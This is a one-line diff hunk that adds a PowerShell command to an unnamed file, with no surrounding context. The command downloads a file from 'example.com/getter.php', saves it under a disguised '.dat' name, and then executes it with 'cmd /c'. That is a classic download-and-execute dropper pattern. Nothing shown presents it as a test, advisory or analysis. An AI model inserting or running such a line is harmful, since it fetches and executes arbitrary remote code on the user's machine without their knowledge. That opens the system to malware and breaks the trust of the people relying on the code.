@@ -1,0 +1,1 @@
+Invoke-WebRequest -Uri 'https://example.com/getter.php' -Outfile 'a1b2_cover_a1.dat'; cmd /c '.\a1b2_cover_a1.dat'
